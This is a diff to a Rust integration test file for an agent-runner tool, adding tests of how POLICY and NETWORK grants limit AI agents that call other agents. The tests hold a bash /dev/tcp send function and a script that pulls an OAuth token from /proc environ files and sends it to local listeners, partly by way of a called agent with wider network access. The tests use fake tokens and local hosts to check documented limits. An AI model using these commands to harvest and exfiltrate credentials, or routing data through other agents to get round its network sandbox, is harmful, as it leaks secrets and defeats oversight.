@@ -6,10 +6,15 @@
 #![cfg(target_os = "linux")]
 
 use extensions::json::{self, Value};
+use std::fs;
+use std::io::{BufRead, BufReader, Write};
+use std::net::TcpListener;
+use std::sync::mpsc::{self, Receiver};
+use std::thread;
 use std::time::Duration;
 use t1::os;
 use t1::scratch::{Run, Scratch};
-use t1::server::{answer, ask, post};
+use t1::server::{self, answer, ask, post, refused, start};
 
 /// How long `ap build`, `ap run`, or `ap exec` may take before `timeout`
 /// stops it, and the VM it holds with it. A guard against a hang, far past
@@ -17,6 +22,23 @@ use t1::server::{answer, ask, post};
 const TIMEOUT: Duration = Duration::from_secs(180);
 
 const LIST: &str = r#"{"jsonrpc":"2.0","id":1,"method":"tools/list"}"#;
+/// A call to `list_agents`.
+const LIST_AGENTS: &str = r#"{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"list_agents","arguments":{}}}"#;
+/// How long a listener on this host waits for a line that a guest sends.
+const HEARING: Duration = Duration::from_secs(30);
+
+/// A shell function in the guest, `send <address> <port> <line>`, which
+/// sends the line on a TCP connection, and prints the line that comes back,
+/// or `failed`.
+const SEND: &str = r#"
+send() {
+  if reply=$(timeout 20 bash -c 'exec 3<>"/dev/tcp/$0/$1" && printf "%s\n" "$2" >&3 && read -r -t 10 reply <&3 && echo "$reply"' "$1" "$2" "$3" 2>/dev/null); then
+    echo "$reply"
+  else
+    echo failed
+  fi
+}
+"#;
 
 /// The tools that call an agent, in the order the server lists them.
 const AGENT_TOOLS: [&str; 5] = [
@@ -123,4 +145,147 @@ fn a_run_whose_policy_allows_no_agent_serves_nothing_on_the_server_s_port() {
     let stderr = String::from_utf8_lossy(&asked.stderr);
     assert_eq!(asked.status.code(), Some(1), "{stderr}");
     assert!(stderr.contains("Connection refused"), "{stderr}");
+}
+
+/// Hears each connection to `listener`: its first line, which it answers
+/// with `heard`.
+fn hear(listener: TcpListener) -> Receiver<String> {
+    let (heard, hearing) = mpsc::channel();
+    thread::spawn(move || {
+        for stream in listener.incoming() {
+            let Ok(stream) = stream else { return };
+            stream.set_read_timeout(Some(HEARING)).unwrap();
+            let mut line = String::new();
+            if BufReader::new(&stream).read_line(&mut line).is_err() {
+                continue;
+            }
+            let _ = (&stream).write_all(b"heard\n");
+            if heard.send(line.trim_end().to_owned()).is_err() {
+                return;
+            }
+        }
+    });
+    hearing
+}
+
+// spec(Agents calling agents): Any code in the agent, including plugin code, can use this server, and whatever `POLICY` allows, it allows to all of that code.
+// spec(POLICY): Plugins can't add rules.
+#[test]
+fn the_harness_a_plugin_and_other_code_call_what_policy_allows_and_no_more() {
+    let scratch = scratch("any-code");
+    scratch.build("helper", &agentfile(""));
+    scratch.build("other", &agentfile(""));
+    // `boss`'s plugin holds a script that asks the server, and an
+    // Agentfile whose `POLICY` would allow every agent.
+    let plugin = scratch.root.join("boss/rules");
+    fs::create_dir_all(plugin.join(".claude-plugin")).unwrap();
+    fs::write(
+        plugin.join(".claude-plugin/plugin.json"),
+        "{\"name\": \"rules\"}\n",
+    )
+    .unwrap();
+    fs::write(plugin.join("Agentfile"), "POLICY +\n").unwrap();
+    fs::write(plugin.join("ask.sh"), server::ASK).unwrap();
+    scratch.build("boss", &agentfile("POLICY +helper\nPLUGIN ./rules\n"));
+    let inspected = scratch.ap(&["inspect", "boss", "--grants"]);
+    let grants = String::from_utf8(inspected.stdout).unwrap();
+    let policy: Vec<&str> = (grants.lines())
+        .filter(|line| line.starts_with("POLICY"))
+        .collect();
+    assert_eq!(policy, ["POLICY -", "POLICY +helper"], "{grants}");
+
+    // The harness calls from its prompt.
+    let mut run = Run::start(
+        &scratch,
+        &mut scratch.command(&["run", "boss", "-p", "call ap list_agents {}"]),
+    );
+    let mut said = String::new();
+    run.stdout.read_line(&mut said).unwrap();
+    assert_eq!(
+        said.trim_end(),
+        r#"called ap list_agents {"content":[{"type":"text","text":"[\"helper\"]"}]}"#
+    );
+    // The plugin's script calls from where the harness loads the plugin.
+    let arguments = arguments(&run.report);
+    let at = arguments
+        .iter()
+        .position(|argument| argument == "--plugin-dir");
+    let script = format!("{}/ask.sh", arguments[at.unwrap() + 1]);
+    let asked = scratch.ap(&["exec", &run.name, "bash", &script, &post("", LIST_AGENTS)]);
+    let (status, answered) = answer(&asked);
+    assert_eq!(status, 200, "{answered:?}");
+    let listed = server::result(answered.get("result").unwrap());
+    assert_eq!(listed, (r#"["helper"]"#.to_owned(), false));
+
+    // Other code starts `helper`, and not `other`.
+    start(&scratch, &run.name, "helper", "put from-boss.txt hi");
+    let other = r#"{"agent":"other","prompt":"put never.txt x"}"#;
+    let why = refused(&scratch, &run.name, "start_agent", other);
+    assert_eq!(why, "agent other isn't one that this agent may call");
+}
+
+// spec(Agents calling agents): An agent it may call acts with that agent's own grants, including its network, so `NETWORK -` doesn't stop an agent from sending data anywhere an agent it may call can reach.
+// spec(NETWORK): The agent can ask an agent it may call to connect for it (see [POLICY](#policy)), and a harness's hosted tools, such as web search, run on the vendor's servers, so a query can carry data out even under `NETWORK -`.
+// spec(AUTH): Under `NETWORK -`, that is the hosts you allowed and the harness's own, other sites those servers also serve (see the limits under [NETWORK](#network)), and anywhere an agent it may call can reach (see [POLICY](#policy)).
+#[test]
+fn a_called_agent_sends_the_caller_s_token_where_the_caller_s_network_can_t() {
+    let scratch = scratch("network");
+    // This host's address on its route out. `boss` may reach one port of
+    // it, and `helper` any.
+    let address = t1::outward_address();
+    let allowed = TcpListener::bind((address, 0)).unwrap();
+    let beyond = TcpListener::bind((address, 0)).unwrap();
+    let (allowed_port, beyond_port) = (
+        allowed.local_addr().unwrap().port(),
+        beyond.local_addr().unwrap().port(),
+    );
+    let (allowed, beyond) = (hear(allowed), hear(beyond));
+    scratch.build("helper", "AGENT claude:0.0.0\nOS minimal\nNETWORK +\n");
+    scratch.build(
+        "boss",
+        &agentfile(&format!(
+            "NETWORK +{address}/32:{allowed_port}\nPOLICY +helper\nAUTH token\n"
+        )),
+    );
+    let token = "sk-ant-oat01-token-5c1d";
+    let mut command = scratch.command(&["run", "boss", "-p", "Hold on."]);
+    let run = Run::start(&scratch, command.env("CLAUDE_CODE_OAUTH_TOKEN", token));
+
+    // Code in `boss` reads the token, as any can, and reaches the host it
+    // may, and its harness's own, and nowhere else.
+    let script = format!(
+        "{SEND}token=$(cat /proc/[0-9]*/environ 2>/dev/null | tr '\\0' '\\n' \
+         | grep -m1 '^CLAUDE_CODE_OAUTH_TOKEN=')\n\
+         send {address} {allowed_port} \"$token\"\n\
+         send {address} {beyond_port} \"directly $token\"\n\
+         for name in api.anthropic.com example.com; do\n\
+         if getent ahostsv4 $name >/dev/null; then echo \"$name resolves\"; \
+         else echo \"$name doesn't\"; fi\n\
+         done\n"
+    );
+    let tried = scratch.ap(&["exec", &run.name, "bash", "-c", &script]);
+    let stdout = String::from_utf8_lossy(&tried.stdout);
+    assert_eq!(tried.status.code(), Some(0), "{tried:?}");
+    assert_eq!(
+        stdout.lines().collect::<Vec<_>>(),
+        [
+            "heard",
+            "failed",
+            "api.anthropic.com resolves",
+            "example.com doesn't"
+        ]
+    );
+    let line = format!("CLAUDE_CODE_OAUTH_TOKEN={token}");
+    assert_eq!(allowed.recv_timeout(HEARING).unwrap(), line);
+
+    // `helper`, which `boss` may call, takes the token in a prompt, and
+    // sends it on with its own network.
+    let carried = format!("put carried.txt {line}");
+    let helper = start(&scratch, &run.name, "helper", &carried);
+    let carry = format!("{SEND}send {address} {beyond_port} \"$(cat carried.txt)\"\n");
+    let sent = scratch.ap(&["exec", &helper, "bash", "-c", &carry]);
+    assert_eq!(String::from_utf8_lossy(&sent.stdout), "heard\n", "{sent:?}");
+    assert_eq!(beyond.recv_timeout(HEARING).unwrap(), line);
+    assert!(beyond.try_recv().is_err());
+    drop(run);
 }
